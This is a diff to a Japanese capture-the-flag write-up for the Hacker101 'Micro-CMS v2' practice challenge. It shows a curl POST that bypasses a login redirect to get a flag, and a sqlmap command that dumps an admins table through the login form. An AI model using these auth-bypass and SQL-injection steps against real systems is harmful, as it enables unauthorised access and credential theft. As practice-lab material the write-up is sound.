@@ -1,5 +1,61 @@
 # Micro-CMS v2
 
+## edit 画面
+
+edit画面にアクセスすると、login画面にリダイレクトされる。
+curlでedit画面をGETすると、その旨がわかりやすい。
+
+```bash
+┌──(kali㉿kali)-[~/hackeone/Micro-CMS_v2]
+└─$ curl -v  -X GET http://35.227.24.107/88ff6b47f1/page/edit/2
+Note: Unnecessary use of -X or --request, GET is already inferred.
+*   Trying 35.227.24.107:80...
+* Connected to 35.227.24.107 (35.227.24.107) port 80 (#0)
+> GET /88ff6b47f1/page/edit/2 HTTP/1.1
+> Host: 35.227.24.107
+> User-Agent: curl/7.74.0
+> Accept: */*
+> 
+* Mark bundle as not supporting multiuse
+< HTTP/1.1 302 FOUND
+< Server: nginx/1.14.0 (Ubuntu)
+< Date: Sun, 06 Mar 2022 07:19:26 GMT
+< Content-Type: text/html; charset=utf-8
+< Content-Length: 219
+< Location: http://35.227.24.107/88ff6b47f1/login
+< Connection: keep-alive
+< 
+<!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 3.2 Final//EN">
+<title>Redirecting...</title>
+<h1>Redirecting...</h1>
+* Connection #0 to host 35.227.24.107 left intact
+<p>You should be redirected automatically to target URL: <a href="/login">/login</a>.  If not click the link.
+```
+
+edit画面にPOSTメソッドを送るとフラグがしゅとくできた。
+
+```bash
+┌──(kali㉿kali)-[~/hackeone/Micro-CMS_v2]
+└─$ curl -v  -X POST http://35.227.24.107/88ff6b47f1/page/edit/2
+*   Trying 35.227.24.107:80...
+* Connected to 35.227.24.107 (35.227.24.107) port 80 (#0)
+> POST /88ff6b47f1/page/edit/2 HTTP/1.1
+> Host: 35.227.24.107
+> User-Agent: curl/7.74.0
+> Accept: */*
+> 
+* Mark bundle as not supporting multiuse
+< HTTP/1.1 200 OK
+< Server: nginx/1.14.0 (Ubuntu)
+< Date: Sun, 06 Mar 2022 07:20:09 GMT
+< Content-Type: text/html; charset=utf-8
+< Content-Length: 76
+< Connection: keep-alive
+< 
+* Connection #0 to host 35.227.24.107 left intact
+^FLAG^fe951b128c6a7511461119901c3812efe86a80bfb7ea3412cfbfc4be8ac56225$FLAG$
+```
+
 ## login画面
 
 ユーザー/パスワードがわからない。
@@ -51,6 +107,6 @@ Table: admins
 ```bash
 $ sqlmap --url http://35.227.24.107/1ad67d1019/login --data="username=aaa&password=bbb" -D level2 -T admins --columns -C id,paddword,username --dump-all
 
-^FLAG^b34a83142e86b570420f2d4bcad0b7d29f9060bbcfdb464c3d8f732597
-716759$FLAG$
+^FLAG^b34a83142e86b570420f2d4bcad0b7d29f9060bbcfdb464c3d8f732597716759$FLAG$
 ```
+
